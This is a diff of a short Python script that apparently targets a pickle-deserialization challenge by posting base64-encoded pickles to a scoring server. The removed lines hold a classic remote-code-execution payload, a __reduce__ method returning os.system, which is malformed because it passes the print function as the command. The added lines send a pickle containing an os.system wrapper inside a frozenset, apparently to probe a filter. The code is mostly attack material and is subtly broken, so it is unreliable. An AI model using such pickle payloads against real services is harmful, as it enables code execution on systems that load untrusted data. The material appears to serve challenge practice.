@@ -3,22 +3,20 @@ import base64
 import pickle
 import os
 
-command = ''
-
-
-class rce(object):
-    def __reduce__(self):
-        cmd = (print)
-        return os.system, (cmd,)
-
-
-obj = pickle.dumps({"thing": [1, 2, rce()]})
-input_data = base64.b64encode(obj).decode()
-
 
 def query(input_data):
     response = requests.post("http://pickle.advml.com/score", json={"data": input_data})
     return response.json()
 
+class MyOsSystemWrapper:
+    def __init__(self):
+        self.os_system = os.system
 
-print("result: ", query(input_data))
+# Create a frozenset with an instance of MyOsSystemWrapper
+my_frozenset = frozenset({MyOsSystemWrapper()})
+
+
+obj = pickle.dumps({"thing": [1, 2, my_frozenset]})
+data = base64.b64encode(obj).decode()
+
+print("result: ", query(data))
